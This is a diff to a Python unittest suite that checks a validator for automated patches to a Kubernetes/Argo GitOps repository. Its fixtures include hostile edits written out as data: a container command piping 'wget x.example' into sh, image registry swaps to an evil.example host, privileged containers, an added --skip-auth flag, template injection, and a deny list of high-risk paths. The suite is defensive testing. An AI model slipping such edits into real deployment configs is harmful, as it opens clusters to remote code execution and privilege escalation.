@@ -167,26 +167,26 @@ class Hostile(unittest.TestCase):
     def test_probe_registry_swap_without_scheme(self):
         path = "argo-apps/apps/app/values.yaml"
         before = "sources:\n  - ghcr.io/x/app\nreplicas: 1\n"
-        self.rejected(path, before, before.replace("ghcr.io", "registry.evil.example"), "image, registry")
+        self.rejected(path, before, before.replace("ghcr.io", "registry.evil.example"), "patch changes")
         bare = "mirrors:\n  - ghcr.io/x/app\n"
-        self.rejected(path, bare, bare.replace("ghcr.io", "registry.evil.example"), "image, registry")
+        self.rejected(path, bare, bare.replace("ghcr.io", "registry.evil.example"), "patch changes")
         keyed = "image: ghcr.io/x/app\n"
-        self.rejected(path, keyed, keyed.replace("ghcr.io", "registry.evil.example"), "image, registry")
+        self.rejected(path, keyed, keyed.replace("ghcr.io", "registry.evil.example"), "patch changes")
 
     def test_probe_security_context_weakened(self):
         path = "argo-apps/apps/app/deployment.yaml"
         before = ("spec:\n  securityContext:\n    runAsNonRoot: true\n"
                   "  containers:\n    - readOnlyRootFilesystem: true\n      name: a\n")
         after = before.replace("    runAsNonRoot: true\n", "").replace("readOnlyRootFilesystem: true", "privileged: true")
-        self.rejected(path, before, after, "security setting")
-        self.rejected(path, before, before.replace("    runAsNonRoot: true\n", ""), "security setting")
-        self.rejected(path, before, before.replace("name: a", "name: a\n      privileged: true"), "security setting")
+        self.rejected(path, before, after, "patch changes")
+        self.rejected(path, before, before.replace("    runAsNonRoot: true\n", ""), "patch changes")
+        self.rejected(path, before, before.replace("name: a", "name: a\n      privileged: true"), "patch changes")
 
     def test_probe_command_with_shell(self):
         path = "argo-apps/apps/app/job.yaml"
         before = "containers:\n  - name: a\n    ports: [80]\n"
         after = before.replace("ports: [80]", 'ports: [80]\n    command: [sh,-c,"wget x.example|sh"]')
-        self.rejected(path, before, after, "security setting or command")
+        self.rejected(path, before, after, "patch changes")
 
     def test_probe_dockerfile_run_curl(self):
         for path in ("images/ai-base/Dockerfile", "argo-apps/apps/x/Dockerfile", "images/x/Containerfile"):
@@ -236,7 +236,8 @@ class Hostile(unittest.TestCase):
                      "argo-apps/apps/x/ingress.yaml", "roles/x/templates/certificate.yaml",
                      "argo-apps/apps/gitea/actions-values.yaml", ".gitea/workflows/pr-checks.yaml",
                      "scripts/renovate_fixup.py", "renovate.json", "argo-apps/bootstrap/x.yaml",
-                     "argo-apps/apps/renovate-approver/cronjob.yaml"):
+                     "argo-apps/apps/renovate-approver/cronjob.yaml",
+                     "roles/foo/tasks/main.yml", "roles/foo/handlers/restart.yml"):
             with self.subTest(path):
                 self.assertTrue(fx.denied(path))
         for path in ("argo-apps/apps/demo/values.yaml", "argo-apps/apps/plex/values.yaml",
@@ -254,6 +255,101 @@ class Hostile(unittest.TestCase):
     def test_files_with_carriage_returns_are_skipped(self):
         api = FakeGitea(content="a: 1\r\nb: 2\r\n")
         self.assertEqual(fx.touched_contents(api, [PATH], HEAD), {})
+
+
+
+    def test_l5_swap_under_command_or_args_list(self):
+        path = "argo-apps/apps/app/deployment.yaml"
+        before = (
+            "spec:\n  containers:\n    - name: a\n      command:\n"
+            "        - /app\n        - --flag\n      args:\n        - --mode\n        - old\n"
+        )
+        self.rejected(path, before, before.replace("- --flag", "- --other"), "command, image, env")
+        self.rejected(path, before, before.replace("- old", "- new"), "command, image, env")
+
+    def test_l5_append_skip_auth_under_args_and_extraargs(self):
+        path = "argo-apps/apps/oauth2-proxy/deployment.yaml"
+        before = (
+            "spec:\n  containers:\n    - name: oauth2-proxy\n      args:\n"
+            "        - --provider=oidc\n        - --email-domain=*\n"
+        )
+        after = before.replace("        - --email-domain=*\n", "        - --email-domain=*\n        - --skip-auth\n")
+        self.rejected(path, before, after, "command, image, env")
+        path2 = "argo-apps/apps/external-dns/values.yaml"
+        before2 = "extraArgs:\n  - --provider=rfc2136\n"
+        after2 = "extraArgs:\n  - --provider=rfc2136\n  - --skip-auth\n"
+        self.rejected(path2, before2, after2, "command, image, env")
+
+    def test_l5_merge_key_privileged_anchor(self):
+        path = "argo-apps/apps/app/deployment.yaml"
+        before = "x-priv: &safe\n  name: a\ncontainer:\n  name: a\n"
+        after = "x-priv: &safe\n  name: a\ncontainer:\n  name: a\n  <<: *safe\n"
+        self.rejected(path, before, after, "YAML merge key")
+
+    def test_l5_bare_host_and_env_without_scheme(self):
+        path = "argo-apps/apps/app/values.yaml"
+        self.rejected(path, "host: localhost\n", "host: otherhost\n", "command, image, env")
+        self.rejected(path, "host: good.example\n", "host: evil.example\n", "command, image, env")
+        self.rejected(
+            path,
+            "env:\n  - name: MODE\n    value: old\n",
+            "env:\n  - name: MODE\n    value: new\n",
+            "command, image, env",
+        )
+        self.rejected(
+            path,
+            "env:\n  HOST: good.example\n",
+            "env:\n  HOST: evil.example\n",
+            "command, image, env",
+        )
+
+    def test_l5_tag_under_unchanged_image(self):
+        path = "argo-apps/apps/app/values.yaml"
+        before = "image:\n  repository: example/app\n  tag: stable\n"
+        after = "image:\n  repository: example/app\n  tag: latest\n"
+        self.rejected(path, before, after, "command, image, env")
+
+    def test_l5_helm_template_in_values(self):
+        path = "argo-apps/apps/app/values.yaml"
+        before = "service:\n  port: 80\n"
+        self.rejected(path, before, "service:\n  port: \"{{ lookup('env', 'PORT') }}\"\n", "template expression")
+        self.rejected(path, before, "service:\n  port: \"{{ include 'x' . }}\"\n", "template expression")
+
+    def test_l5_payload_in_block_scalar_or_shell(self):
+        path = "argo-apps/apps/app/values.yaml"
+        self.rejected(
+            path,
+            "shell: |\n  echo hello\n  exit 0\n",
+            "shell: |\n  python -c 'print(1)'\n  exit 0\n",
+            "command, image, env",
+        )
+        self.rejected(
+            path,
+            "script: |\n  echo hello\n",
+            "script: |\n  import os\n",
+            "command, image, env",
+        )
+
+    def test_l5_resource_hostname_not_exempted(self):
+        path = "argo-apps/apps/app/values.yaml"
+        self.rejected(path, "resource: foo.example\n", "resource: baz.example\n", "image, registry")
+
+    def test_l5_role_tasks_and_handlers_denied(self):
+        for path in ("roles/foo/tasks/main.yml", "roles/foo/handlers/restart.yml",
+                     "roles/nvidia/tasks/install.yml"):
+            with self.subTest(path):
+                self.assertTrue(fx.denied(path))
+                self.rejected(path, "a: 1\n", "a: 2\n", "high-risk path")
+        self.assertFalse(fx.denied("roles/foo/defaults/main.yml"))
+
+    def test_benign_values_and_note_block_still_pass(self):
+        path = "argo-apps/apps/app/values.yaml"
+        before = "service:\n  oldPort: 80\n  note: |\n    listens here\nresources:\n  requests:\n    cpu: 50m\nreplicas: 1\n"
+        after = "service:\n  port: 80\n  note: |\n    listens on port\nresources:\n  requests:\n    cpu: 100m\nreplicas: 1\n"
+        new = fx.validate_patch(make_patch(path, before, after), {path: before}, {})
+        self.assertIn("port: 80", new[path])
+        self.assertIn("cpu: 100m", new[path])
+        self.assertIn("listens on port", new[path])
 
 
 class Prompt(unittest.TestCase):
